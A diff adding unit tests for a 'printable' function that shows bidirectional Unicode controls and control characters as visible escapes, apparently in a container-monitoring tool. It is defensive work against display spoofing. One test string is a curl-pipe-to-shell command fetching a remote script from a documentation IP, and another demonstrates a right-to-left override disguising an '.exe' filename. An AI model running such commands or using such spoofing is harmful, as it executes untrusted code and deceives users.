@@ -1,5 +1,5 @@
 import { describe, expect, it } from 'vitest'
-import { commandLine, count, shortContainerId, shortExecId } from './ids'
+import { commandLine, count, printable, shortContainerId, shortExecId } from './ids'
 
 describe('ids', () => {
   it('shortens an exec ID to an ellipsis and its last 8 characters', () => {
@@ -26,5 +26,24 @@ describe('ids', () => {
     expect(count(6180)).toBe('6,180')
     expect(count(0)).toBe('0')
     expect(count(1234567)).toBe('1,234,567')
+  })
+})
+
+describe('printable', () => {
+  it('names a bidirectional control instead of obeying it', () => {
+    expect(printable('harmless ‮fdp.exe -- and more')).toBe('harmless ⟨U+202E⟩fdp.exe -- and more')
+    expect(printable('‪‫‬‭⁦⁧⁨⁩‎‏؜')).toBe(
+      '⟨U+202A⟩⟨U+202B⟩⟨U+202C⟩⟨U+202D⟩⟨U+2066⟩⟨U+2067⟩⟨U+2068⟩⟨U+2069⟩⟨U+200E⟩⟨U+200F⟩⟨U+061C⟩',
+    )
+  })
+
+  it('writes a newline and a tab as escapes and names the other controls', () => {
+    expect(printable('first\nsecond\tthird')).toBe('first\\nsecond\\tthird')
+    expect(printable('nul\u0000bell\u0007del\u007F')).toBe('nul⟨U+0000⟩bell⟨U+0007⟩del⟨U+007F⟩')
+  })
+
+  it('leaves every other character alone', () => {
+    expect(printable('/usr/bin/curl -fsSL http://203.0.113.7/x.sh | sh 見 é')).toBe('/usr/bin/curl -fsSL http://203.0.113.7/x.sh | sh 見 é')
+    expect(printable('')).toBe('')
   })
 })
